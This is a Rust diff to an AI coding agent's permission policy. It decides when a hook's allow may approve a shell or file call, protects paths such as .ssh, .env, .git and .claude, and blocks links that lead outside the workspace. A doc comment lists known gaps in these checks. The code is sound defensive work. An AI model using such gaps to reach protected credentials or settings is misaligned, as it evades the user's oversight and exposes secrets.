@@ -186,6 +186,86 @@ impl Launch {
     }
 }
 
+/// Why a typed allow cannot settle a path. Only measured refusals
+/// change the message shown for an otherwise unanswered question.
+#[derive(Debug, PartialEq, Eq)]
+pub enum HookBlock {
+    Ordinary,
+    Write(PathBuf),
+    Sensitive(PathBuf),
+    Symlink { path: PathBuf, target: PathBuf },
+}
+
+#[derive(Clone, Copy)]
+enum Protected {
+    Settings,
+    Sensitive,
+    Private,
+}
+
+const PROTECTED_NAMES: &[(&str, Protected)] = &[
+    // Treating .ryuzi like .claude is Ryuzi's own choice.
+    (".ryuzi", Protected::Settings),
+    (".claude", Protected::Settings),
+    (".git", Protected::Sensitive),
+    (".vscode", Protected::Sensitive),
+    (".idea", Protected::Sensitive),
+    (".mcp.json", Protected::Sensitive),
+    (".env", Protected::Private),
+    (".ssh", Protected::Private),
+];
+
+fn protected_name(name: &str) -> Option<Protected> {
+    if !name.starts_with('.') {
+        return None;
+    }
+    let name = name.trim_end_matches(['.', ' ']);
+    PROTECTED_NAMES
+        .iter()
+        .find_map(|&(key, kind)| key.eq_ignore_ascii_case(name).then_some(kind))
+}
+
+fn protected_pattern(read: &[(char, Read)]) -> bool {
+    hook_text_words(read).any(|word| {
+        if !word
+            .iter()
+            .any(|item| matches!(item, ('*' | '?' | '[', Read::Bare)))
+        {
+            return false;
+        }
+        // Quoted metacharacters are literal and cannot occur in a protected name.
+        let text: String = word
+            .iter()
+            .filter(|(_, k)| *k != Read::Mark)
+            .map(|&(c, k)| match (c, k) {
+                ('*' | '?' | '[' | ']', Read::Literal | Read::Double) => '_',
+                _ => c,
+            })
+            .collect();
+        let value = hook_option_value(&text).unwrap_or(&text);
+        value.split(['/', '\\', '=']).any(|part| {
+            if !part.starts_with('.') || !part.contains(['*', '?', '[']) {
+                return false;
+            }
+            let mut builder = ignore::overrides::OverrideBuilder::new("");
+            let Ok(glob) = builder
+                .add(&part.to_ascii_lowercase())
+                .and_then(|b| b.build())
+            else {
+                return false;
+            };
+            PROTECTED_NAMES
+                .iter()
+                .any(|(name, _)| glob.matched(name, false).is_whitelist())
+        })
+    })
+}
+
+fn mentions_protected_name(text: &str) -> bool {
+    text.split(|c: char| c.is_whitespace() || "/\\'\"=;:|&<>(){}`,+%!#".contains(c))
+        .any(|part| protected_name(part.strip_prefix('@').unwrap_or(part)).is_some())
+}
+
 /// The directories a call's paths are judged against: the working directories of the Workspace,
 /// its project root first, which relative paths and rule patterns start from, and the home
 /// directory.
@@ -239,34 +319,74 @@ impl Places {
             .find(|dir| inside(path, dir))
     }
 
-    /// Withhold a hook's allow for protected targets Ryuzi can read from
-    /// Write, Edit, NotebookEdit or one of the six file commands.
-    pub fn hook_target(&self, path: &Path) -> bool {
-        let Some(relative) = self
-            .holding(path)
-            .and_then(|root| path.strip_prefix(root).ok())
-        else {
-            return false;
+    /// Judge a resolved operand against the working directories' own targets.
+    pub fn hook_roots(
+        &self,
+        resolve: impl Fn(&Path, bool) -> Option<PathBuf>,
+    ) -> Result<Self, HookBlock> {
+        let working = self
+            .working
+            .iter()
+            .map(|root| resolve(root, true))
+            .collect::<Option<_>>()
+            .ok_or(HookBlock::Ordinary)?;
+        let home = self.home.as_deref().and_then(|home| resolve(home, false));
+        Ok(Self { working, home })
+    }
+
+    fn contains_root(&self, path: &Path) -> bool {
+        path.parent().is_none()
+            || self
+                .working
+                .iter()
+                .chain(&self.home)
+                .any(|dir| inside(dir, path))
+    }
+
+    /// Check both the spelling and the target of a link before granting a call.
+    pub fn hook_target(&self, path: &Path, write: bool) -> Result<(), HookBlock> {
+        self.check_hook_target(path, write, false)
+    }
+
+    fn check_hook_target(&self, path: &Path, write: bool, shell: bool) -> Result<(), HookBlock> {
+        let relative = match self.holding(path) {
+            Some(root) => path.strip_prefix(root).map_err(|_| HookBlock::Ordinary)?,
+            // Git Bash also has outside paths rooted at / without a drive.
+            None if path.is_absolute() || shell && path.has_root() => path,
+            None => return Err(HookBlock::Ordinary),
         };
-        !relative.components().any(|part| {
-            let name = part.as_os_str().to_string_lossy().to_ascii_lowercase();
-            name.contains(':')
+        for part in relative.components() {
+            if let Component::Prefix(prefix) = part {
+                if matches!(
+                    prefix.kind(),
+                    std::path::Prefix::Disk(_) | std::path::Prefix::VerbatimDisk(_)
+                ) {
+                    continue;
+                }
+                return Err(HookBlock::Ordinary);
+            }
+            let name = part.as_os_str().to_str().ok_or(HookBlock::Ordinary)?;
+            if name.contains(':')
                 || name
                     .as_bytes()
                     .windows(2)
                     .any(|pair| pair[0] == b'~' && pair[1].is_ascii_digit())
-                || matches!(
-                    name.trim_end_matches(['.', ' ']),
-                    ".ryuzi"
-                        | ".git"
-                        | ".claude"
-                        | ".vscode"
-                        | ".idea"
-                        | ".ssh"
-                        | ".env"
-                        | ".mcp.json"
-                )
-        })
+            {
+                return Err(HookBlock::Ordinary);
+            }
+            match protected_name(name) {
+                Some(Protected::Settings) => return Err(HookBlock::Write(path.to_owned())),
+                Some(Protected::Sensitive) => return Err(HookBlock::Sensitive(path.to_owned())),
+                // hb-protected-inside-e and hb-protected-inside-f cover only Write in the Workspace.
+                Some(Protected::Private)
+                    if !write || self.holding(path).is_none() || name.ends_with(['.', ' ']) =>
+                {
+                    return Err(HookBlock::Ordinary)
+                }
+                _ => {}
+            }
+        }
+        Ok(())
     }
 
     /// `path` resolved against the project root, `.` and `..` removed.
@@ -473,6 +593,12 @@ fn edit_rule_tools(tool: &str) -> &'static [&'static str] {
     }
 }
 
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum HookShell {
+    Measured(String),
+    Wildcard { incoming: bool },
+}
+
 /// The rules in effect, each with its source, and the mode.
 #[derive(Debug, Clone, Default, PartialEq, Eq)]
 pub struct Policy {
@@ -480,6 +606,8 @@ pub struct Policy {
     allow: Vec<(Rule, Source)>,
     deny: Vec<(Rule, Source)>,
     ask: Vec<(Rule, Source)>,
+    // Only on the copy used to judge a single PreToolUse allow.
+    hook_shell: Option<HookShell>,
 }
 
 impl Policy {
@@ -517,6 +645,92 @@ impl Policy {
     /// Adds an allow rule from `source`.
     pub fn allow(&mut self, rule: Rule, source: Source) {
         self.allow.push((rule, source));
+    }
+
+    /// A hook's allow settles the ordinary question for one call. Ryuzi keeps
+    /// three bounds. A working directory, the home folder and their ancestors
+    /// cannot be removed, moved or overwritten as a whole. A protected name
+    /// cannot be reached. A link cannot be followed from inside the working
+    /// directories to outside.
+    ///
+    /// These bounds apply to what the reader can read of the command text,
+    /// including each part's words after shell quoting is removed, redirection
+    /// targets and values attached to options. They do not judge what a program
+    /// does on its own through interpreter code, a script file or an operation
+    /// on the current directory without naming it. Such an opaque call runs in
+    /// `fixtures/extensions/pretooluse-allow-reach-print.json`, case `ha-unread-a`.
+    /// If a part cannot be read at all, `Err(HookBlock::Ordinary)` adds no rule
+    /// and leaves the decision without a hook in place.
+    ///
+    /// Known limits
+    /// - A file name that itself holds a quote character.
+    /// - A link reached through an attached option value with no path punctuation (`-Calias`).
+    /// - A link among a pattern's matches.
+    /// - An earlier part of a command preparing what a later part uses.
+    /// - `xargs` fed from a file.
+    pub fn allow_hook_shell(
+        &mut self,
+        command: &str,
+        places: &Places,
+        shell_home: Option<&str>,
+        resolve: impl Fn(&Path, bool) -> Option<PathBuf>,
+    ) -> Result<(), HookBlock> {
+        let roots = places.hook_roots(&resolve)?;
+        let home = places
+            .home
+            .as_deref()
+            .filter(|home| shell_home.is_some_and(|shell| Path::new(shell) == *home));
+        let joined = joined_lines(command);
+        let (read, closed) = lex(joined.trim_matches([' ', '\t']));
+        if !closed || command.contains(HOME_MARK) {
+            return Err(HookBlock::Ordinary);
+        }
+        let plain = word_text(&read);
+        let tree_and_root = tree_word_and_root(&read, &plain, places, &roots, &resolve);
+        if tree_and_root && tree_names_root(&joined, true) {
+            return Err(HookBlock::Ordinary);
+        }
+        let mut grant = check_hook_paths(command, &read, places, &roots, home, &resolve)?;
+        // A message or file named like a tree command gets only the ordinary rule.
+        if tree_and_root && matches!(grant, Some(HookShell::Measured(_))) {
+            grant = Some(HookShell::Wildcard { incoming: false });
+        }
+        // Punctuation and quoted spaces can belong to a single component.
+        if !matches!(grant, Some(HookShell::Measured(_)))
+            && (mentions_protected_name(command)
+                || mentions_protected_name(&plain)
+                || protected_pattern(&read))
+        {
+            return Err(HookBlock::Ordinary);
+        }
+        if matches!(grant, Some(HookShell::Wildcard { .. }))
+            && !shell_targets_allowed(&joined, places, home, |tree, path| {
+                let Some(target) = resolve(path, false) else {
+                    return false;
+                };
+                if tree && (places.contains_root(path) || roots.contains_root(&target)) {
+                    return false;
+                }
+                places.check_hook_target(path, false, true).is_ok()
+                    && roots.check_hook_target(&target, false, true).is_ok()
+                    && (places.holding(path).is_none() || roots.holding(&target).is_some())
+            })
+        {
+            return Err(HookBlock::Ordinary);
+        }
+        self.hook_shell = grant;
+        if self.measured_shell(command) {
+            return Ok(());
+        }
+        // An exact or whole-tool rule would skip checks for hidden syntax.
+        self.allow(
+            Rule {
+                tool: "Bash".into(),
+                content: Some("*".into()),
+            },
+            Source::Session,
+        );
+        Ok(())
     }
 
     /// The `kind` rules in effect, each with its source.
@@ -580,17 +794,32 @@ impl Policy {
                 let prior = self.decide_bash(command, places);
                 // Resolving a path inside the Workspace never supplies a grant.
                 // Interactive Plan uses Default for the original evaluator only.
-                if matches!(shell_mode, Mode::Default | Mode::AcceptEdits)
+                // A fallback wildcard needs the path pass even in DontAsk, which
+                // converts its question to a denial at the end of this function.
+                let wildcard = matches!(self.hook_shell, Some(HookShell::Wildcard { .. }));
+                if (matches!(shell_mode, Mode::Default | Mode::AcceptEdits) || wildcard)
                     && !self
                         .allow
                         .iter()
                         .any(|(r, _)| r.tool == "Bash" && r.content.is_none())
                 {
-                    if let Some(ask) = outside::check(self, command, &prior, places, &resolve) {
-                        return Decision::Ask(ask);
+                    if self.measured_shell(command) {
+                        return prior;
                     }
+                    let mut ask = outside::check(self, command, &prior, places, &resolve);
+                    if wildcard && ask.is_none() && matches!(prior, Decision::Allow(_)) {
+                        // A read such as cat checks only the resolved path. An
+                        // incoming link still needs approval for its spelling.
+                        ask = if self.hook_shell == Some(HookShell::Wildcard { incoming: true }) {
+                            Some(Ask::Command(command.to_owned()))
+                        } else {
+                            unchecked_operand(command, places, &resolve)
+                        };
+                    }
+                    ask.map_or(prior, Decision::Ask)
+                } else {
+                    prior
                 }
-                prior
             }
             Call::Edit { tool, path } => self.decide_edit(tool, path, places),
             Call::Read(path) => self.decide_read(path, places),
@@ -672,6 +901,10 @@ impl Policy {
             Decision::Ask(_) if self.mode == Mode::DontAsk => Decision::Deny(Denial::DontAsk),
             decision => decision,
         }
+    }
+
+    fn measured_shell(&self, command: &str) -> bool {
+        matches!(&self.hook_shell, Some(HookShell::Measured(text)) if text == command)
     }
 
     /// The decision for a Bash command: the one of its readings ([`Policy::decide_readings`]),
@@ -973,6 +1206,9 @@ impl Policy {
         }
         if self.mode == Mode::BypassPermissions {
             return Decision::Allow(Grant::Mode);
+        }
+        if self.measured_shell(command) {
+            return Decision::Allow(Grant::Rule(Source::Session));
         }
         let whole_tool = self
             .allow
@@ -2318,25 +2554,561 @@ fn file_command(
     (!paths.is_empty()).then(|| (name.clone(), paths))
 }
 
-/// Withhold a hook's allow for protected targets read from the six file commands.
-/// Where Ryuzi cannot read a target (tee, inline interpreter code, git config),
-/// it judges the command as under the user's own allow rule. The hook's author
-/// is responsible for those commands.
-pub fn shell_targets_allowed(
+// A wildcard must also stop at paths the ordinary operand reader skips:
+// attached file options and paths of unlisted commands such as chmod.
+fn unchecked_operand(
     command: &str,
     places: &Places,
-    allowed: impl Fn(&Path) -> bool,
+    resolve: &impl Fn(&Path, bool) -> Option<PathBuf>,
+) -> Option<Ask> {
+    for part in split_command(&joined_lines(command)) {
+        let Some(cmd) = wrappers::unwrapped(&shell_words(&part), false) else {
+            continue;
+        };
+        let mut options = true;
+        for arg in &cmd.args {
+            if options && arg == "--" {
+                options = false;
+                continue;
+            }
+            let word = if options && arg.starts_with('-') {
+                hook_option_value(arg).or_else(|| arg.get(2..).filter(|_| !arg.starts_with("--")))
+            } else if operands::action(&cmd.name).is_none() {
+                Some(arg.as_str())
+            } else {
+                None
+            };
+            let Some(word) = word.filter(|s| !s.is_empty()) else {
+                continue;
+            };
+            if !word.contains(['/', '\\', ':'])
+                && word != ".."
+                && !matches!(cmd.name.as_str(), "chmod" | "touch")
+            {
+                continue;
+            }
+            let path = if word.starts_with("~/") {
+                places.directory(word)
+            } else {
+                shell_path(word, places)
+            };
+            let Some(root) = places.holding(&path) else {
+                return outside_question(&cmd.name, &[(path, word.to_owned())], places);
+            };
+            if places.hook_target(&path, false).is_err()
+                || !resolve(root, true)
+                    .zip(resolve(&path, false))
+                    .is_some_and(|(root, target)| {
+                        target.starts_with(root) && places.hook_target(&target, false).is_ok()
+                    })
+            {
+                return Some(Ask::Command(part));
+            }
+        }
+    }
+    None
+}
+
+fn hook_supported(name: &str) -> bool {
+    FILE_COMMANDS.contains(&name) || matches!(name, "cat" | "ls" | "echo" | "chmod")
+}
+
+fn tree_command(name: &str) -> bool {
+    matches!(name, "rm" | "rmdir" | "cp" | "mv")
+}
+
+fn hook_text_words(read: &[(char, Read)]) -> impl Iterator<Item = &[(char, Read)]> {
+    read.split(|&(c, kind)| kind == Read::Bare && (c.is_whitespace() || ";|&<>()`".contains(c)))
+        .filter(|word| !word.is_empty())
+}
+
+// Look across parts and inside quoted command text, even when a wrapper
+// separates the tree command from the word that supplies its operand.
+fn tree_word_and_root(
+    read: &[(char, Read)],
+    plain: &str,
+    places: &Places,
+    roots: &Places,
+    resolve: &impl Fn(&Path, bool) -> Option<PathBuf>,
+) -> bool {
+    let separator = |c: char| c.is_whitespace() || ";|&<>()`'\"".contains(c);
+    let mut words = plain.split(separator).filter(|s| !s.is_empty());
+    if !words.clone().any(|word| tree_command(wrappers::name(word))) {
+        return false;
+    }
+    let names_root = |word: &str| {
+        let word = hook_option_value(word).unwrap_or(word);
+        if matches!(word, "~" | "$HOME" | "${HOME}" | "/") {
+            return true;
+        }
+        let home = ["~/", "$HOME/", "${HOME}/"]
+            .iter()
+            .find_map(|prefix| word.strip_prefix(prefix));
+        let path = if let Some(rest) = home {
+            let Some(home) = &places.home else {
+                return true;
+            };
+            normalize(&home.join(rest))
+        } else {
+            shell_path(word, places)
+        };
+        if word.starts_with("//") || word.starts_with('\\') {
+            return true;
+        }
+        places.contains_root(&path)
+            || resolve(&path, false).is_some_and(|target| roots.contains_root(&target))
+    };
+    // Also keep each quoted path intact when a directory contains spaces.
+    words.any(names_root)
+        || hook_text_words(read)
+            .map(word_text)
+            .any(|word| word.contains(separator) && names_root(&word))
+}
+
+fn tree_names_root(command: &str, inspect_quotes: bool) -> bool {
+    split_command(command).iter().any(|part| {
+        let part = part.trim_matches(['(', ')']);
+        let read = lex(part).0;
+        let words = hook_words(&read, &mut [false; 2], true)
+            .map_or_else(|| shell_words(part), |(words, _)| words);
+        [false, true].into_iter().any(|wide| {
+            let Some(cmd) = wrappers::unwrapped(&words, wide) else {
+                return false;
+            };
+            if tree_command(&cmd.name) {
+                return true;
+            }
+            if !inspect_quotes
+                || !matches!(cmd.name.as_str(), "sh" | "bash" | "zsh" | "dash" | "eval")
+            {
+                return false;
+            }
+            hook_text_words(&read)
+                .filter(|word| {
+                    word.iter()
+                        .any(|item| matches!(item, ('\'' | '"', Read::Mark)))
+                })
+                .map(word_text)
+                .any(|text| cmd.args.contains(&text) && tree_names_root(&text, false))
+        })
+    })
+}
+
+fn hook_option_value(word: &str) -> Option<&str> {
+    if let Some(long) = word.strip_prefix("--") {
+        return long.split_once('=').map(|(_, value)| value);
+    }
+    let short = word.strip_prefix('-')?;
+    let value = short.trim_start_matches(|c: char| c.is_ascii_alphabetic());
+    if value.len() == short.len() {
+        return None;
+    }
+    if value.starts_with(['.', '/', '~']) {
+        return Some(value);
+    }
+    if let Some(file) = short[1..].strip_prefix('@') {
+        return Some(file);
+    }
+    short[1..].contains(['/', '\\']).then_some(&short[1..])
+}
+
+fn hook_option_path(
+    value: &str,
+    places: &Places,
+    home: Option<&Path>,
+) -> Result<PathBuf, HookBlock> {
+    if let Some(rest) = value.strip_prefix('~') {
+        if !rest.starts_with('/') {
+            return Err(HookBlock::Ordinary);
+        }
+        return hook_operand(&format!("{HOME_MARK}{rest}"), places, home, false);
+    }
+    hook_path(value, places, home, false)
+}
+
+fn shell_targets_allowed(
+    command: &str,
+    places: &Places,
+    home: Option<&Path>,
+    mut allowed: impl FnMut(bool, &Path) -> bool,
 ) -> bool {
     split_command(&opened_groups(command)).iter().all(|part| {
-        let read = lex(part).0;
-        let first = word_text(read.split(word_space).next().unwrap_or_default());
+        let marked = mark_home(part);
+        let (read, closed) = lex(marked.as_deref().unwrap_or(part));
+        let Some((words, targets)) = hook_words(&read, &mut [false; 2], true) else {
+            return false;
+        };
+        let Some((first, args)) = words.split_first() else {
+            return false;
+        };
         // A later relative path may no longer name a target under the starting directory.
-        if matches!(first.as_str(), "cd" | "pushd" | "popd") {
+        if !closed || matches!(first.as_str(), "cd" | "pushd" | "popd") {
             return false;
         }
-        file_command(part, &read, places)
-            .is_none_or(|(_, paths)| paths.iter().all(|(path, _)| allowed(path)))
+        let tree = tree_command(first);
+        let strict = !hook_supported(first) || tree;
+        let mut options = true;
+        for word in args {
+            if options && word == "--" {
+                options = false;
+                continue;
+            }
+            // hc-in-h names a Git revision, not a file alias.
+            if options && first == "git" && word.strip_prefix("HEAD~").is_some_and(decimal) {
+                continue;
+            }
+            let (path, check_root) = if options && word.starts_with('-') {
+                let Some(value) = hook_option_value(word) else {
+                    continue;
+                };
+                (hook_option_path(value, places, home), true)
+            } else {
+                (hook_operand(word, places, home, hook_pattern(first)), tree)
+            };
+            if !path.is_ok_and(|path| allowed(check_root, &path)) {
+                return false;
+            }
+        }
+        targets.iter().all(|word| {
+            hook_operand(word, places, home, false).is_ok_and(|path| allowed(strict, &path))
+        })
     })
+}
+
+/// Read one part while the lexer still distinguishes operators from quoted text.
+/// The stdout and stderr limits apply across the whole command.
+fn hook_words(
+    part: &[(char, Read)],
+    redirected: &mut [bool; 2],
+    wildcard: bool,
+) -> Option<(Vec<String>, Vec<String>)> {
+    let mut words = Vec::new();
+    let mut targets = Vec::new();
+    let mut at = 0;
+    let bare = |i, c| part.get(i) == Some(&(c, Read::Bare));
+    while at < part.len() {
+        if word_space(&part[at]) {
+            at += 1;
+            continue;
+        }
+        let stderr = bare(at, '2') && bare(at + 1, '>');
+        let extra = wildcard && (bare(at, '1') || bare(at, '&')) && bare(at + 1, '>');
+        let output = stderr || extra || bare(at, '>');
+        if output {
+            let slot = &mut redirected[usize::from(stderr)];
+            if *slot {
+                return None;
+            }
+            *slot = true;
+            at += 1 + usize::from(stderr || extra);
+            if stderr && bare(at, '&') && bare(at + 1, '1') {
+                at += 2;
+                if part.get(at).is_some_and(|item| !word_space(item)) {
+                    return None;
+                }
+                continue;
+            }
+            if !stderr && (bare(at, '>') || wildcard && bare(at, '&')) {
+                at += 1;
+            }
+            while part.get(at).is_some_and(word_space) {
+                at += 1;
+            }
+        }
+        let start = at;
+        let mut home = false;
+        while at < part.len()
+            && !word_space(&part[at])
+            && !bare(at, '>')
+            && !(wildcard && bare(at, '&') && bare(at + 1, '>'))
+        {
+            match part[at] {
+                ('?' | '[', Read::Bare) if wildcard => {}
+                ('~', Read::Bare) if wildcard && at > start => {}
+                ('~', Read::Bare)
+                    if at == start
+                        && (bare(at + 1, '/') || part.get(at + 1).is_none_or(word_space)) =>
+                {
+                    home = true
+                }
+                ('$', Read::Bare)
+                    if at == start
+                        && part[at..]
+                            .iter()
+                            .take(6)
+                            .map(|&(c, _)| c)
+                            .eq("$HOME/".chars()) =>
+                {
+                    home = true
+                }
+                ('$' | '`', Read::Bare | Read::Double)
+                | ('<' | '&' | '(' | ')' | '{' | '}' | '?' | '[' | '#' | '~', Read::Bare) => {
+                    return None
+                }
+                _ => {}
+            }
+            at += 1;
+        }
+        let mut word = word_text(&part[start..at]);
+        if word.is_empty() || bare(at, '>') && decimal(&word) {
+            return None;
+        }
+        if home {
+            word.replace_range(
+                ..word.find('/').unwrap_or(word.len()),
+                &HOME_MARK.to_string(),
+            );
+        }
+        if output {
+            targets.push(word);
+        } else {
+            words.push(word);
+        }
+    }
+    Some((words, targets))
+}
+
+/// A rejected path must not fall back to a wildcard. Only unread syntax and
+/// unmeasured combinations still need the ordinary Bash path checks.
+fn check_hook_paths(
+    command: &str,
+    read: &[(char, Read)],
+    places: &Places,
+    roots: &Places,
+    home: Option<&Path>,
+    resolve: &impl Fn(&Path, bool) -> Option<PathBuf>,
+) -> Result<Option<HookShell>, HookBlock> {
+    use HookBlock::Ordinary;
+    let wildcard = Some(HookShell::Wildcard { incoming: false });
+    if command.contains(['\r', '\n']) || command.contains(unicode_blank) {
+        return Ok(wildcard);
+    }
+    let mut rest = match read {
+        [('(', Read::Bare), inner @ .., (')', Read::Bare)] => inner,
+        other => other,
+    };
+    let mut measured = true;
+    let mut incoming = false;
+    let mut outside = false;
+    let mut redirected = [false; 2];
+    loop {
+        let end = rest
+            .iter()
+            .enumerate()
+            .position(|(i, &(c, k))| {
+                k == Read::Bare
+                    && (matches!(c, '|' | ';')
+                        || c == '&' && (i == 0 || rest[i - 1] != ('>', Read::Bare)))
+            })
+            .unwrap_or(rest.len());
+        let (part, tail) = rest.split_at(end);
+        let Some((words, targets)) = hook_words(part, &mut redirected, false) else {
+            return Ok(wildcard);
+        };
+        let (name, args) = words.split_first().ok_or(Ordinary)?;
+        let name = name.as_str();
+        if matches!(name, "cd" | "pushd" | "popd") {
+            return Err(Ordinary);
+        }
+        let supported = hook_supported(name);
+        measured &= supported;
+        if !supported && name.contains(['/', '\\', ':']) {
+            return Ok(wildcard);
+        }
+        let tree = tree_command(name);
+        let mut check = |path: &Path, measured_write: bool, check_root: bool| {
+            let resolved = resolve(path, false).ok_or(Ordinary)?;
+            if check_root && (places.contains_root(path) || roots.contains_root(&resolved)) {
+                return Err(Ordinary);
+            }
+            for operand in [path, &resolved] {
+                if let Err(block) = places.check_hook_target(operand, false, true) {
+                    return Err(if measured_write { block } else { Ordinary });
+                }
+            }
+            let inside = places.holding(path).is_some();
+            let target_inside = roots.holding(&resolved).is_some();
+            if inside && !target_inside {
+                return Err(HookBlock::Symlink {
+                    path: path.to_owned(),
+                    target: resolved,
+                });
+            }
+            incoming |= !inside && target_inside;
+            outside |= !inside;
+            Ok(())
+        };
+        // If a read and a redirection name the same file, the write determines
+        // the refusal text.
+        for word in targets {
+            check(
+                &hook_operand(&word, places, home, false)?,
+                supported && name != "chmod",
+                !supported || tree,
+            )?;
+        }
+        let mut paths = Vec::new();
+        let mut options = true;
+        for (index, word) in args.iter().enumerate() {
+            // hc-out-a names an octal mode. Never skip a path after the mode.
+            if name == "chmod" && index == 0 {
+                if matches!(word.len(), 3 | 4) && word.bytes().all(|b| matches!(b, b'0'..=b'7')) {
+                    continue;
+                }
+                measured = false;
+            }
+            if options && word == "--" {
+                options = false;
+                measured = false;
+                continue;
+            }
+            if options && word.starts_with('-') {
+                if matches!(
+                    (name, word.as_str()),
+                    ("mkdir", "-p" | "-v") | ("rm", "-rf") | ("cp", "-r") | ("mv", "-f")
+                ) {
+                    continue;
+                }
+                if name == "touch" {
+                    if let Some(file) = word
+                        .strip_prefix("--reference=")
+                        .or_else(|| word.strip_prefix("-r"))
+                    {
+                        check(&hook_operand(file, places, home, false)?, false, true)?;
+                        continue;
+                    }
+                }
+                if !supported {
+                    if let Some(value) = hook_option_value(word) {
+                        check(&hook_option_path(value, places, home)?, false, true)?;
+                        continue;
+                    }
+                }
+                if supported || word.contains(['/', '\\', ':', '=']) {
+                    return Ok(wildcard);
+                }
+                continue;
+            }
+            // Opaque command text (ha-unread-a) is not a file operand.
+            if !supported && word.contains(['"', '<', '>']) && !written_absolute(word) {
+                continue;
+            }
+            if word.contains('*')
+                && word
+                    .rsplit(['/', '\\'])
+                    .next()
+                    .is_some_and(|f| f.starts_with('.'))
+            {
+                measured = false;
+            }
+            let path = hook_operand(word, places, home, hook_pattern(name))?;
+            // The home expansions in n101 grant ordinary files only. A
+            // protected home path keeps the no-hook question.
+            check(
+                &path,
+                FILE_COMMANDS.contains(&name) && !word.starts_with(HOME_MARK),
+                tree,
+            )?;
+            paths.push(path);
+        }
+        if matches!(name, "cp" | "mv") {
+            let (dest, sources) = paths.split_last().ok_or(Ordinary)?;
+            if sources.is_empty() {
+                return Err(Ordinary);
+            }
+            // Into a directory, each source supplies an implicit basename.
+            if resolve(dest, true).is_some() {
+                for source in sources {
+                    check(&dest.join(source.file_name().ok_or(Ordinary)?), true, tree)?;
+                }
+            }
+        }
+        rest = match tail {
+            [] => break,
+            [('&', Read::Bare), ('&', Read::Bare), more @ ..]
+            | [('|', Read::Bare), ('|', Read::Bare), more @ ..]
+            | [('|' | ';', Read::Bare), more @ ..] => more,
+            _ => return Ok(wildcard),
+        };
+    }
+    Ok(if measured && !incoming {
+        Some(HookShell::Measured(command.to_owned()))
+    } else if outside {
+        Some(HookShell::Wildcard { incoming })
+    } else {
+        None
+    })
+}
+
+fn hook_pattern(name: &str) -> bool {
+    // hc-out-k and hc-in-d check the directory only. A link among the
+    // matches is not resolved. ls leaves it alone, touch changes its target's time.
+    !hook_supported(name) || matches!(name, "touch" | "ls")
+}
+
+fn hook_operand(
+    word: &str,
+    places: &Places,
+    home: Option<&Path>,
+    pattern: bool,
+) -> Result<PathBuf, HookBlock> {
+    let path = hook_path(word, places, home, pattern)?;
+    if word.starts_with('/') && !path.is_absolute() {
+        return Err(HookBlock::Ordinary);
+    }
+    Ok(path)
+}
+
+fn hook_path(
+    word: &str,
+    places: &Places,
+    home: Option<&Path>,
+    pattern: bool,
+) -> Result<PathBuf, HookBlock> {
+    use HookBlock::Ordinary;
+    if word.is_empty()
+        || word.starts_with("//")
+        || word.starts_with('\\')
+        || word.as_bytes().get(1) == Some(&b':') && !written_absolute(word)
+        || cfg!(windows) && word.contains('%')
+    {
+        return Err(Ordinary);
+    }
+    // Collapsing a named directory followed by .. would skip resolving a link.
+    // hc-out-d covers only leading parent components.
+    let below_home = word.strip_prefix(HOME_MARK);
+    let mut named = false;
+    for part in below_home.unwrap_or(word).split(['/', '\\']) {
+        match part {
+            ".." if named => return Err(Ordinary),
+            "" | "." | ".." => {}
+            _ => named = true,
+        }
+    }
+    let mut path = if let Some(rest) = below_home {
+        let below = Path::new(rest.trim_start_matches('/'));
+        if below.as_os_str().is_empty()
+            || below.has_root()
+            || matches!(below.components().next(), Some(Component::Prefix(_)))
+        {
+            return Err(Ordinary);
+        }
+        let home = home.ok_or(Ordinary)?;
+        let path = normalize(&home.join(below));
+        if same_path(&path, home) {
+            return Err(Ordinary);
+        }
+        path
+    } else {
+        normalize(&shell_path(word, places))
+    };
+    if word.contains('*') || pattern && word.contains(['?', '[']) {
+        let file = word.rsplit(['/', '\\']).next().ok_or(Ordinary)?;
+        if !pattern || word[..word.len() - file.len()].contains(['*', '?', '[']) || !path.pop() {
+            return Err(Ordinary);
+        }
+    }
+    Ok(path)
 }
 
 /// The path a shell word names: Git Bash's drive form, `/d/…` or `/d`, names that drive's folder,
@@ -2544,10 +3316,432 @@ mod tests {
     }
 
     #[test]
+    fn hook_shell_measured_forms() {
+        let places = Places {
+            working: vec![std::env::current_dir().unwrap()],
+            home: None,
+        };
+        let measured = |command| {
+            let mut policy = Policy::default();
+            policy
+                .allow_hook_shell(command, &places, None, |path, _| Some(path.to_owned()))
+                .is_ok()
+                && policy.measured_shell(command)
+        };
+        for command in [
+            "(echo one)",               // hc-in-b
+            "cat notes.txt >> log.txt", // hc-in-c
+            "ls *.txt",                 // hc-in-d
+            "mkdir -v sub",             // hc-in-f
+            "echo one 2>&1",            // hc-in-g
+        ] {
+            assert!(measured(command), "{command}");
+        }
+        for command in [
+            "touch $HOME/file",
+            "touch ~/file",
+            "touch $OTHER/file",
+            "touch .*.txt",
+            "touch */file",
+            "touch -c file",
+            "chmod invalid file",
+            "echo one > a >> b",
+            "echo one 2> a 2>&1",
+            "echo one 2>> log",
+            "((echo one))",
+            "(cd sub && touch file)",
+            "tee file",
+        ] {
+            assert!(!measured(command), "{command}");
+        }
+    }
+
+    fn hook_shell_policy(command: &str) -> Result<Policy, HookBlock> {
+        let root = std::env::current_dir().unwrap();
+        hook_shell_policy_at(
+            command,
+            &Places {
+                working: vec![root.clone()],
+                home: Some(root.join("home")),
+            },
+        )
+    }
+
+    fn hook_shell_policy_at(command: &str, places: &Places) -> Result<Policy, HookBlock> {
+        let home = places.home.as_deref().and_then(Path::to_str);
+        let mut policy = Policy::default();
+        policy.allow_hook_shell(command, places, home, |path, _| Some(path.to_owned()))?;
+        Ok(policy)
+    }
+
+    #[test]
+    fn hook_shell_ordinary_operands() {
+        #[track_caller]
+        fn check(command: &str) {
+            let places = places();
+            for mode in [Mode::Default, Mode::DontAsk] {
+                let mut policy = Policy {
+                    mode,
+                    ..Policy::default()
+                };
+                let mut expected = policy.clone();
+                expected.allow(
+                    Rule {
+                        tool: "Bash".into(),
+                        content: Some("*".into()),
+                    },
+                    Source::Session,
+                );
+                assert_eq!(
+                    policy.allow_hook_shell(command, &places, None, |p, _| Some(p.into())),
+                    Ok(()),
+                    "{command} {mode:?}"
+                );
+                assert_eq!(policy.allow, expected.allow, "{command} {mode:?}");
+                assert!(!policy.measured_shell(command), "{command} {mode:?}");
+                assert_eq!(
+                    policy.decide(Call::Bash(command), &places),
+                    expected.decide(Call::Bash(command), &places),
+                    "{command} {mode:?}"
+                );
+            }
+        }
+
+        check("eslint .");
+        check("pytest .");
